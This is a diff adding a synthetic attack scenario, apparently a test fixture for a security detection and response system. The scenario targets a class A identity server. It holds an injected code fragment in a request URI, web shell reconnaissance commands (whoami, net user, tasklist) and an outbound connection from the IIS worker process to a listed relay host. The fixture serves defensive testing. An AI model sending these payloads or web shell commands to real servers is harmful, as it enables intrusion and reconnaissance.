@@ -1,0 +1,66 @@
+# Synthetic scenario (review 3, cross-cutting rule 4: class A). The target is a class A server (identity
+# tier). The agent enumerates builds at tempo and drives a parameter-command shell; the server also connects OUT to
+# listed agentic infrastructure (AIA-11o). Any automated block must be a human-release block (separate address
+# object + policy, or notify-only): never the FortiGate IPS quarantine / banned-user API, never an expiring block.
+# Web-only evidence: no host action.
+id: atk22_class_a_destination_attack
+kind: attack
+title: Class A destination - tempo web shell plus outbound call to listed infrastructure; only human-release blocks
+provenance:
+  - 'review 3 (Sentinel playbook sent class A through the banned-user quarantine API; AIA-11o class A lifecycle)'
+seed: 2222
+domain: corp.example.org
+assets:
+  - {host: idp01, ip: 192.0.2.72, site: sso.example.org, class: A, role: iis, os: WindowsServer2022}
+actors:
+  agent: 203.0.113.222
+  listed: 203.0.113.223
+ioc: [203.0.113.223]
+events:
+  - t: 0
+    type: web_request
+    step: '${sp}'
+    src: agent
+    method: GET
+    uri: '/:”,1) #If P=0 End Sub Shared Sub New Dim r=HttpContext.Current.Response r.Headers(“X-Marker”)=“ok” r.End End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.${build}_none_x/default.aspx/'
+    query: x
+    status: '${st}'
+    ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0'
+    bytes: '${by}'
+    repeat: 8
+    every: 1.4
+    jitter: 0.3
+    vary:
+      build: ['15713.0', '15744.0', '15920.100', '14305.0', '15552.0', '15000.0', '15100.0', '15806.0']
+      st: [404, 404, 404, 404, 404, 404, 404, 200]
+      sp: [FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, VERIFY]
+      by: [2213, 2213, 2213, 2213, 2213, 2213, 2213, 394]
+  - t: 30
+    type: web_request
+    src: agent
+    method: GET
+    uri: /uploads/u.aspx
+    query: 'cmd=${c}'
+    status: 200
+    ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0'
+    bytes: 980
+    repeat: 4
+    every: 1.6
+    jitter: 0.2
+    vary:
+      c: [whoami, 'ipconfig /all', 'net user', 'tasklist /v']
+  - {t: 60, type: network_conn, host: idp01, image: w3wp.exe, dst: listed, dst_port: 443, remote_host: 'relay.listed.example.net', repeat: 2, every: 15}
+expected:
+  aia:
+    - {id: AIA-05, confidence: High, via: [web]}
+    - {id: AIA-07, confidence: Medium, via: [web]}
+    - {id: AIA-11o, confidence: Medium, via: [fw, edr]}
+  forbid_actions: [block, kill, quarantine, isolate]
+  top_confidence: High
+  target_class: A
+  response:
+    A: 'auto: block IP (no expiry, human release), kill process, quarantine file; page now; isolation human-approved (<15 min)'
+    B: 'auto: block IP, kill process tree, quarantine file, recycle app pool; isolation one-click'
+    C: 'auto-isolate + block IP + collect investigation package'
+    D: 'auto-isolate + block IP'
+    E: 'auto-isolate'
